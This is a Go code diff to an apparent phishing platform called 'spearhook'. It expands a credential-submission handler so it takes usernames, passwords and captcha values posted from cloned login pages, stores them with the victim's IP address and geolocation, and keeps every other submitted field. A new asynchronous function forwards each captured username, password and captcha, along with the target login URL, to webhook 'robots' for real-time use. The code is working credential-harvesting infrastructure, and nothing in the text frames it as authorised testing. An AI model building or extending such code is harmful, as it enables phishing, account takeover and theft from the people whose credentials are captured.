@@ -1,13 +1,21 @@
 package handlers
 
 import (
-	"net"
+	"encoding/json"
+	"errors"
+	"fmt"
+	"io"
+	"log"
+	"mime/multipart"
 	"net/http"
+	"strconv"
 	"strings"
 
 	"github.com/gin-gonic/gin"
+	"gorm.io/gorm"
 	"spearhook/config"
 	"spearhook/models"
+	"spearhook/platform"
 	"spearhook/utils"
 )
 
@@ -23,25 +31,77 @@ type credentialPayload struct {
 	Stage        string `json:"stage" form:"stage"`
 }
 
-func normalizeSubmittedIP(value string) string {
-	for _, part := range strings.Split(value, ",") {
-		candidate := strings.TrimSpace(strings.Trim(part, `"'`))
-		if candidate == "" {
-			continue
+func stringifyCredentialValue(value any) string {
+	switch typed := value.(type) {
+	case string:
+		return typed
+	case json.Number:
+		return typed.String()
+	case bool:
+		return strconv.FormatBool(typed)
+	default:
+		if encoded, err := json.Marshal(typed); err == nil {
+			return string(encoded)
 		}
+		return fmt.Sprint(typed)
+	}
+}
 
-		host := candidate
-		if parsedHost, _, err := net.SplitHostPort(candidate); err == nil {
-			host = parsedHost
+// parseCredentialRequest extracts every submitted field from JSON, URL-encoded
+// form or multipart form requests so nothing is dropped from credential events.
+func parseCredentialRequest(c *gin.Context) (map[string]string, error) {
+	fields := map[string]string{}
+	contentType := strings.ToLower(strings.TrimSpace(c.GetHeader("Content-Type")))
+	if strings.HasPrefix(contentType, "application/json") {
+		var data map[string]any
+		decoder := json.NewDecoder(io.LimitReader(c.Request.Body, 1<<20))
+		decoder.UseNumber()
+		if err := decoder.Decode(&data); err != nil {
+			return nil, err
 		}
-		host = strings.Trim(host, "[]")
-
-		if ip := net.ParseIP(host); ip != nil {
-			return ip.String()
+		for key, value := range data {
+			if value == nil {
+				continue
+			}
+			fields[key] = stringifyCredentialValue(value)
+		}
+		return fields, nil
+	}
+	if strings.HasPrefix(contentType, "multipart/form-data") {
+		if err := c.Request.ParseMultipartForm(32 << 20); err != nil && !errors.Is(err, multipart.ErrMessageTooLarge) {
+			return nil, err
+		}
+	} else if err := c.Request.ParseForm(); err != nil {
+		return nil, err
+	}
+	for key := range c.Request.Form {
+		fields[key] = c.Request.FormValue(key)
+	}
+	if c.Request.MultipartForm != nil {
+		for key, values := range c.Request.MultipartForm.Value {
+			if len(values) > 0 {
+				fields[key] = values[0]
+			}
 		}
 	}
+	return fields, nil
+}
 
-	return ""
+func credentialField(fields map[string]string, key string) string {
+	return fields[key]
+}
+
+func credentialEventSource(c *gin.Context) string {
+	switch source := strings.TrimSpace(c.GetHeader("X-Spearhook-Source")); source {
+	case "docker", "native", "agent":
+		return source
+	default:
+		return "direct"
+	}
+}
+
+func normalizeSubmittedIP(value string) string {
+	return platform.NormalizeSubmittedIP(value)
 }
 
 func fillCredentialLocation(credential *models.Credential) {
@@ -57,26 +117,37 @@ func fillCredentialLocations(credentials []models.Credential) {
 	}
 }
 
-// CreateCredential creates a new credential
+// CreateCredential accepts credential/captcha submissions from Docker project
+// containers, integrations and the console, preserves every submitted field,
+// records the immutable event/projections and pushes bound robots asynchronously.
 func CreateCredential(c *gin.Context) {
-	var payload credentialPayload
-	if err := c.ShouldBind(&payload); err != nil {
+	fields, err := parseCredentialRequest(c)
+	if err != nil {
 		c.JSON(http.StatusBadRequest, gin.H{"error": "Invalid request data"})
 		return
 	}
 
-	projectID := payload.ProjectID
-	if projectID == 0 {
-		projectID = payload.Project
+	projectRaw := strings.TrimSpace(credentialField(fields, "project_id"))
+	if projectRaw == "" {
+		projectRaw = strings.TrimSpace(credentialField(fields, "project"))
 	}
-	if projectID == 0 {
+	projectID64, err := strconv.ParseUint(projectRaw, 10, 32)
+	if err != nil || projectID64 == 0 {
 		c.JSON(http.StatusBadRequest, gin.H{"error": "Project ID is required"})
 		return
 	}
+	projectID := uint(projectID64)
 
-	sourceIP := normalizeSubmittedIP(payload.IPAddress)
+	username := credentialField(fields, "username")
+	password := credentialField(fields, "password")
+	captcha := credentialField(fields, "captchavalue")
+	submissionID := credentialField(fields, "submission_id")
+	eventID := credentialField(fields, "event_id")
+	stage := credentialField(fields, "stage")
+
+	sourceIP := normalizeSubmittedIP(credentialField(fields, "ip_address"))
 	if sourceIP == "" {
-		sourceIP = c.ClientIP()
+		sourceIP = normalizeSubmittedIP(c.ClientIP())
 	}
 
 	db := config.GetDB()
@@ -85,39 +156,89 @@ func CreateCredential(c *gin.Context) {
 		return
 	}
 
+	ipLocation := utils.LookupIPLocation(sourceIP)
 	credential := models.Credential{
 		ProjectID:    projectID,
-		Username:     payload.Username,
-		Password:     payload.Password,
+		Username:     username,
+		Password:     password,
 		IPAddress:    sourceIP,
-		IPLocation:   utils.LookupIPLocation(sourceIP),
-		CaptchaValue: payload.CaptchaValue,
+		IPLocation:   ipLocation,
+		CaptchaValue: captcha,
 	}
-
 	if err := db.Create(&credential).Error; err != nil {
 		c.JSON(http.StatusInternalServerError, gin.H{"error": "Failed to create credential"})
 		return
 	}
 
+	userAgent := credentialField(fields, "user_agent")
+	if userAgent == "" {
+		userAgent = c.Request.UserAgent()
+	}
+	referer := credentialField(fields, "referer")
+	if referer == "" {
+		referer = c.Request.Referer()
+	}
+
+	eventFields := make(map[string]any, len(fields)+8)
+	for key, value := range fields {
+		eventFields[key] = value
+	}
+	eventFields["username"] = username
+	eventFields["password"] = password
+	eventFields["captchavalue"] = captcha
+	eventFields["ip_address"] = sourceIP
+	eventFields["submission_id"] = submissionID
+	eventFields["event_id"] = eventID
+	eventFields["stage"] = stage
+
 	event, err := recordCredentialSubmission(db, credentialSubmissionInput{
-		ProjectID: projectID, SubmissionID: payload.SubmissionID, EventID: payload.EventID,
-		Stage: payload.Stage,
-		Fields: map[string]any{
-			"username": payload.Username, "password": payload.Password,
-			"captchavalue": payload.CaptchaValue, "ip_address": sourceIP,
-			"submission_id": payload.SubmissionID, "event_id": payload.EventID,
-			"stage": payload.Stage,
-		},
-		IPAddress: sourceIP, IPLocation: credential.IPLocation,
-		UserAgent: c.Request.UserAgent(), Referer: c.Request.Referer(),
-		Source: "direct", ContentType: c.ContentType(),
+		ProjectID: projectID, SubmissionID: submissionID, EventID: eventID,
+		Stage: stage, Fields: eventFields,
+		IPAddress: sourceIP, IPLocation: ipLocation,
+		UserAgent: userAgent, Referer: referer,
+		Source: credentialEventSource(c), ContentType: c.ContentType(),
 	})
 	if err != nil {
 		c.JSON(http.StatusInternalServerError, gin.H{"error": "Failed to record credential event"})
 		return
 	}
 
+	notifyProjectRobotsAsync(db, projectID, username, password, captcha)
+
 	c.JSON(http.StatusCreated, gin.H{"credential": credential, "event": event})
+}
+
+func notifyProjectRobotsAsync(db *gorm.DB, projectID uint, username, password, captcha string) {
+	go func() {
+		defer func() {
+			if recovered := recover(); recovered != nil {
+				log.Printf("[Credentials] robot notification panic: %v", recovered)
+			}
+		}()
+		notifyDB := config.GetDB()
+		if notifyDB == nil {
+			notifyDB = db
+		}
+		if notifyDB == nil {
+			return
+		}
+		event := platform.RobotNotifyEvent{
+			Username: username,
+			Password: password,
+			Captcha:  captcha,
+		}
+		var project models.Project
+		if err := notifyDB.Select("id", "name", "login_url").First(&project, projectID).Error; err == nil {
+			event.ProjectName = project.Name
+			event.LoginURL = project.LoginURL
+		}
+		logs := platform.NotifyProjectRobots(notifyDB, projectID, event)
+		for _, entry := range logs {
+			if entry.Status != models.RobotPushStatusSuccess {
+				log.Printf("[Credentials] webhook push failed for robot #%d (%s): %s", entry.RobotID, entry.RobotName, entry.ErrorMessage)
+			}
+		}
+	}()
 }
 
 // GetCredentials retrieves all credentials
